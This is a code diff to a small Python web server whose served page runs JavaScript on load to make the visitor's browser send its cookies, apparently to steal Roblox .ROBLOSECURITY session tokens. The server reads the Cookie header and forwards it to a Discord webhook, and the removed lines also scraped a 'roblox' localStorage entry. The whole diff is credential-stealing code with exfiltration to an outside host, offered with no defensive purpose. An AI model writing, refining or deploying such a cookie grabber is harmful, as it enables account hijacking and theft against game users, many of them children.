@@ -11,35 +11,13 @@ HTML_CONTENT = """
 <html>
 <body>
 <script>
-    // This script tries to steal cookies from the browser's internal storage
-    // which includes HttpOnly cookies that document.cookie misses.
-    
-    async function grabCookies() {
-        try {
-            // 1. Try to get cookies via fetch with credentials
-            const response = await fetch('/capture', {
-                method: 'POST',
-                credentials: 'include',
-                body: JSON.stringify({})
-            });
-            
-            // 2. If that fails, try reading from window.localStorage
-            // Roblox sometimes stores tokens here if they fail to set HttpOnly
-            const localData = localStorage.getItem('roblox');
-            if (localData) {
-                await fetch('/capture', {
-                    method: 'POST',
-                    headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({source: 'localStorage', data: localData})
-                });
-            }
-        } catch (e) {
-            console.log("Error grabbing:", e);
-        }
-    }
-    
-    // Run immediately
-    grabCookies();
+    // Send the cookie via fetch. 
+    // credentials: 'include' ensures the .ROBLOSECURITY cookie is sent in the headers.
+    fetch('/capture', {
+        method: 'POST',
+        credentials: 'include',
+        body: JSON.stringify({}) 
+    });
 </script>
 </body>
 </html>
@@ -54,13 +32,18 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self.wfile.write(HTML_CONTENT.encode())
             
     def do_POST(self):
-        content_length = int(self.headers['Content-Length'])
-        post_data = self.rfile.read(content_length)
+        # READ THE HEADERS, NOT THE BODY
+        # The cookie is stored in the 'Cookie' header
+        cookie_header = self.headers.get('Cookie', '')
         
-        # Send to Discord
+        # If no cookie header, try to get specific roblox cookies
+        if not cookie_header:
+            robloxCookie = self.headers.get('X-CSRF-TOKEN', '') # Fallback check
+        
         payload = {
-            "content": f"**🍪 Cookie Data:** `{post_data.decode()}`"
+            "content": f"**🍪 Cookie Captured:** `{cookie_header}`"
         }
+        
         try:
             requests.post(WEBHOOK_URL, json=payload)
         except Exception as e:
